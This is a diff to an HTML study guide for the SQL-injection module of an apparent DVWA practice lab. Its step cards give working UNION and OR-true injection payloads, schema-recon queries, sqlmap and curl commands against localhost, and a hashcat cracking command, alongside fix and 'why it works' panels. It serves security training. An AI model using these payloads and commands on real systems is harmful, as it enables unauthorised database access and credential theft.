@@ -63,6 +63,32 @@
   footer{color:var(--mut);font-size:12.5px;border-top:1px solid var(--line);margin-top:34px;padding-top:18px}
   .legend{display:flex;flex-wrap:wrap;gap:16px;font-size:12.5px;color:var(--mut)}
   @media(max-width:1000px){.wrap{grid-template-columns:1fr}nav.side{display:none}main{padding:24px 16px 80px}.grid2{grid-template-columns:1fr}}
+  /* --- execution-first runbook layout --- */
+  .runbar{background:#13203a;border:1px solid #27406b;border-radius:9px;padding:9px 13px;margin:16px 0 6px;font-size:13.5px;color:#cfe0f5}
+  .runbar b{color:#fff}
+  .lvl{border:1px solid var(--line);border-radius:11px;margin:14px 0;overflow:hidden}
+  .lvl-head{display:flex;align-items:center;gap:9px;padding:10px 14px;font-weight:600;font-size:14.5px;border-left:4px solid var(--line)}
+  .lvl-head.low{background:#10251a;border-left-color:#2f6f3a}
+  .lvl-head.med{background:#241f10;border-left-color:#8a6d1f}
+  .lvl-head.high{background:#2a1810;border-left-color:#9a4420}
+  .lvl-head.imp{background:#161b27;border-left-color:#4a5675}
+  .lvl-body{padding:4px 16px 14px}
+  .step{display:flex;gap:11px;margin:13px 0}
+  .step .n{flex:0 0 23px;height:23px;border-radius:50%;background:var(--acc);color:#fff;font-size:12.5px;font-weight:700;display:flex;align-items:center;justify-content:center;margin-top:1px}
+  .step .t{flex:1;min-width:0}
+  .step .t pre{margin:6px 0 0}
+  .lbl{display:inline-block;font-size:10px;font-weight:700;letter-spacing:.6px;text-transform:uppercase;padding:2px 8px;border-radius:5px;margin-bottom:5px}
+  .l-paste{background:#2a2110;color:#f0a24b;border:1px solid #6b5420}
+  pre.pay{border-left:3px solid var(--acc2);background:#0b0f14}
+  .expect{background:#0e1f16;border:1px solid #1f6f3a;border-radius:8px;padding:8px 12px;color:#bdf0cd;font-size:13px;margin-top:6px}
+  .expect b{color:#7ee0a0}
+  .whyfix{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-top:12px}
+  .whyfix>div{border:1px solid var(--line);border-radius:8px;padding:9px 12px;font-size:12.8px;background:var(--panel2)}
+  .whyfix .hd{font-size:10px;font-weight:700;letter-spacing:.6px;text-transform:uppercase;margin-bottom:4px}
+  .why .hd{color:#79c0ff}.fix .hd{color:#c89bf0}
+  details.more{background:transparent;border:1px dashed var(--line);margin-top:10px}
+  details.more>summary{font-weight:500;font-size:12.5px;color:var(--mut)}
+  @media(max-width:1000px){.whyfix{grid-template-columns:1fr}}
 </style>
 </head>
 <body>
@@ -465,42 +491,77 @@ User-Agent: reCAPTCHA
 <!-- ===================== 07 SQLi ===================== -->
 <section class="mod" id="m7">
   <h3><span class="mn">07 · SQL Injection</span></h3>
-  <div class="meta"><span class="pill p-info">OWASP A03:2021 Injection</span><span class="pill p-cwe">CWE-89</span><span class="pill p-warn">FACT: Likely (mappings)</span></div>
-  <p>"User ID" box → <code>SELECT first_name, last_name FROM users WHERE user_id = '$id'</code>. Two columns returned → UNION has 2 columns.</p>
+  <div class="meta"><span class="pill p-info">OWASP A03:2021 Injection</span><span class="pill p-cwe">CWE-89</span><span class="pill p-ok">EVIDENCE: VERIFIED on this instance</span></div>
+  <p><b>The bug:</b> the "User ID" box is dropped into <code>SELECT first_name, last_name FROM users WHERE user_id = '$id'</code>. Two columns come back, so every UNION below selects <b>two</b> columns. <b>Goal:</b> read data you shouldn't — ending with the five password hashes.</p>
+  <div class="runbar">▶ <b>Run it:</b> log in → left menu <b>SQL Injection</b> → set <b>DVWA Security = Low</b> (DVWA Security menu) → the input is the <b>User ID</b> text box.</div>
 
-  <details><summary><span class="lv lv-low">LOW</span> string concat, in-band <span class="stars">★</span><span class="sp">reveal</span></summary>
-  <div class="inner">
-    <pre>1' OR '1'='1              <span class="c"># dump all rows</span>
-' UNION SELECT user, password FROM users-- -     <span class="c"># creds (MD5 hashes)</span>
-' UNION SELECT @@version, database()-- -
-' UNION SELECT table_name, 2 FROM information_schema.tables-- -</pre>
-    <p>Crack the MD5s (<code>5f4dcc3b5aa765d61d8327deb882cf99</code> = <code>password</code>). Or just automate:</p>
-    <pre>sqlmap -u "http://localhost:4280/vulnerabilities/sqli/?id=1&amp;Submit=Submit" \
-  --cookie="PHPSESSID=$SID; security=low" --batch --dump -T users</pre>
-    <p><span class="pill p-ok">EVIDENCE: VERIFIED</span> — reproduced on this instance (2026-11-30): all 5 users dumped and cracked (admin/gordonb/1337/pablo/smithy). <b>Secondary finding:</b> passwords are <b>unsalted MD5</b> — admin and smithy share the same hash, proving no per-user salt (<span class="pill p-cwe">CWE-916</span> weak hash + <span class="pill p-cwe">CWE-759</span> missing salt). Fix: bcrypt/argon2id. See the worked finding card in Reporting.</p>
-  </div></details>
+  <div class="lvl">
+    <div class="lvl-head low"><span class="lv lv-low">LOW</span> · raw string concatenation <span class="stars">★</span></div>
+    <div class="lvl-body">
+      <div class="step"><span class="n">1</span><div class="t">Prove the injection. In the <b>User ID</b> box, paste this and click <b>Submit</b>:
+        <div class="lbl l-paste">Paste into User ID</div><pre class="pay">' OR '1'='1</pre>
+        <div class="expect"><b>Expect:</b> instead of one user, the page lists <b>several</b> First name / Surname rows — the <code>OR '1'='1</code> made the WHERE always true.</div></div></div>
+      <div class="step"><span class="n">2</span><div class="t">Dump the credentials (usernames + password hashes):
+        <div class="lbl l-paste">Paste into User ID</div><pre class="pay">' UNION SELECT user, password FROM users-- -</pre>
+        <div class="expect"><b>Expect:</b> five rows where <b>First name</b> = username and <b>Surname</b> = the 32-char MD5 hash, e.g. <code>admin / 5f4dcc3b…cf99</code>.</div></div></div>
+      <div class="step"><span class="n">3</span><div class="t">Crack the hashes. Save the 5 hashes one per line in <code>hashes.txt</code>, then:
+        <div class="lbl l-paste">Run in your terminal</div><pre class="pay">hashcat -m 0 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt --quiet</pre>
+        <div class="expect"><b>Expect:</b> admin=<code>password</code>, gordonb=<code>abc123</code>, 1337=<code>charley</code>, pablo=<code>letmein</code>, smithy=<code>password</code>. <b>Verified on your box (2026-11-30).</b></div></div></div>
+      <div class="whyfix">
+        <div class="why"><div class="hd">Why it works</div> Your input is concatenated straight into <code>…WHERE user_id='$id'</code> — the closing <code>'</code> breaks out of the string, and <code>-- -</code> comments out the rest.</div>
+        <div class="fix"><div class="hd">Fix (impossible.php)</div> PDO prepared statement with a bound <code>:id</code> + <code>is_numeric()</code> guard. Store passwords as bcrypt/argon2id, never unsalted MD5. <span class="pill p-cwe">CWE-89</span></div>
+      </div>
+      <details class="more"><summary>More — schema recon &amp; sqlmap automation</summary><div class="inner">
+        <div class="lbl l-paste">Recon (paste into User ID)</div><pre class="pay">' UNION SELECT @@version, database()-- -
+' UNION SELECT table_name, 2 FROM information_schema.tables WHERE table_schema=database()-- -
+' UNION SELECT column_name, 2 FROM information_schema.columns WHERE table_name='users'-- -</pre>
+        <div class="lbl l-paste">Automate (terminal — get PHPSESSID from DevTools ▸ Application ▸ Cookies)</div><pre class="pay">sqlmap -u "http://localhost:4280/vulnerabilities/sqli/?id=1&amp;Submit=Submit" \
+  --cookie="PHPSESSID=&lt;yours&gt;; security=low" --batch --dump -T users</pre>
+      </div></details>
+    </div>
+  </div>
 
-  <details><summary><span class="lv lv-med">MEDIUM</span> dropdown + <code>mysqli_real_escape_string</code>, numeric <span class="stars">★★</span><span class="sp">reveal</span></summary>
-  <div class="inner">
-    <p>Input comes from a POST dropdown and is escaped, but it's used <b>numerically</b> (no quotes in the query): <code>WHERE user_id = $id</code>. Escaping doesn't help an unquoted integer context — inject directly (via Burp, since the UI is a dropdown):</p>
-    <pre>id=1 UNION SELECT user, password FROM users-- -
-id=1 OR 1=1</pre>
-    <p class="map">Lesson: <code>mysqli_real_escape_string</code> only protects <em>quoted string</em> contexts. An unquoted numeric parameter is wide open despite escaping. Classic false sense of security.</p>
-  </div></details>
+  <div class="lvl">
+    <div class="lvl-head med"><span class="lv lv-med">MEDIUM</span> · dropdown + escaping, but numeric context <span class="stars">★★</span></div>
+    <div class="lvl-body">
+      <div class="step"><span class="n">1</span><div class="t">The UI is now a dropdown and input is run through <code>mysqli_real_escape_string()</code> — but used <b>unquoted</b> (<code>WHERE user_id = $id</code>), so escaping is useless. You can't type in a dropdown, so intercept the POST in <b>Burp</b> (or use curl) and replace the <code>id</code> value:
+        <div class="lbl l-paste">Set the POST body to</div><pre class="pay">id=1 UNION SELECT user, password FROM users-- -&amp;Submit=Submit</pre></div></div>
+      <div class="step"><span class="n">2</span><div class="t">Or with curl:
+        <div class="lbl l-paste">Run in your terminal</div><pre class="pay">curl -s "http://localhost:4280/vulnerabilities/sqli/" \
+  --cookie "PHPSESSID=&lt;yours&gt;; security=medium" \
+  --data "id=1 UNION SELECT user,password FROM users-- -&amp;Submit=Submit"</pre>
+        <div class="expect"><b>Expect:</b> same five user/hash rows — no quotes needed because the value sits in a numeric context.</div></div></div>
+      <div class="whyfix">
+        <div class="why"><div class="hd">Why it works</div> <code>mysqli_real_escape_string</code> only neutralises quotes <em>inside a quoted string</em>. An unquoted integer parameter needs no quote to inject — the escaping protects nothing here.</div>
+        <div class="fix"><div class="hd">Fix</div> Same as Low: parameterised query. Escaping is not a substitute for binding. <span class="pill p-cwe">CWE-89</span></div>
+      </div>
+    </div>
+  </div>
 
-  <details><summary><span class="lv lv-high">HIGH</span> separate-page input + <code>LIMIT 1</code> <span class="stars">★★★</span><span class="sp">reveal</span></summary>
-  <div class="inner">
-    <p>The ID is set via a separate window/session var to defeat trivial automation, and the query appends <code>LIMIT 1</code>. Comment out the limit:</p>
-    <pre>' UNION SELECT user, password FROM users-- -
-<span class="c"># the trailing LIMIT 1 is neutralised by the -- - comment</span></pre>
-    <p class="map">Lesson: moving input to another request only raises automation friction; the injection class is identical. Point sqlmap at the input page with <code>--second-order</code> if needed.</p>
-  </div></details>
+  <div class="lvl">
+    <div class="lvl-head high"><span class="lv lv-high">HIGH</span> · input on a separate page + <code>LIMIT 1</code> <span class="stars">★★★</span></div>
+    <div class="lvl-body">
+      <div class="step"><span class="n">1</span><div class="t">The ID is submitted from a separate pop-up (a session var) to break trivial automation, and the query ends in <code>LIMIT 1</code>. Open the "Click here to change your ID" window, and in <b>its</b> input box paste:
+        <div class="lbl l-paste">Paste into the pop-up's ID box</div><pre class="pay">' UNION SELECT user, password FROM users-- -</pre></div></div>
+      <div class="step"><span class="n">2</span><div class="t">Submit it, then go back to the main page and reload the result.
+        <div class="expect"><b>Expect:</b> the full user/hash list again — the <code>-- -</code> comments out the trailing <code>LIMIT 1</code>, so it no longer caps you to one row.</div></div></div>
+      <div class="whyfix">
+        <div class="why"><div class="hd">Why it works</div> Moving input to another request only adds friction for scanners; the injection class is unchanged, and your comment kills the <code>LIMIT 1</code>.</div>
+        <div class="fix"><div class="hd">Fix</div> Parameterised query + server-side bounds. For sqlmap use <code>--second-order</code> pointing at the result page. <span class="pill p-cwe">CWE-89</span></div>
+      </div>
+    </div>
+  </div>
 
-  <details><summary><span class="lv lv-imp">IMPOSSIBLE</span> the reference fix <span class="sp">reveal</span></summary>
-  <div class="inner">
-    <p><code>impossible.php</code> uses <b>PDO prepared statements</b> with a bound parameter, checks the input <code>is_numeric</code>, uses the anti-CSRF token, and returns exactly one row. Parameterisation removes the injection entirely regardless of input.</p>
-    <p><b>Fix to recommend:</b> parameterised queries / ORM bind params everywhere; never concatenate. <span class="pill p-cwe">CWE-89</span>. <span class="pill p-warn">FACT: Likely</span></p>
-  </div></details>
+  <div class="lvl">
+    <div class="lvl-head imp"><span class="lv lv-imp">IMPOSSIBLE</span> · the reference fix (read, don't attack)</div>
+    <div class="lvl-body">
+      <p style="margin:8px 0"><b>View Source</b> on this level — it's the fix you'll recommend in reports. <code>impossible.php</code> uses a <b>PDO prepared statement</b> with a bound parameter, an <code>is_numeric()</code> check, the anti-CSRF token, and returns exactly one row. Parameterisation removes the injection entirely, whatever the input.</p>
+      <div class="whyfix">
+        <div class="why"><div class="hd">Takeaway</div> The low→impossible diff <em>is</em> the dev lesson: the bug isn't "missing escaping," it's "building SQL from strings at all."</div>
+        <div class="fix"><div class="hd">Report line</div> "Use parameterised queries / ORM bind params everywhere; never concatenate user input into SQL." <span class="pill p-cwe">CWE-89</span> · OWASP A03 <span class="pill p-warn">(reconfirm edition)</span></div>
+      </div>
+    </div>
+  </div>
 </section>
 
 <!-- ===================== 08 BLIND SQLi ===================== -->
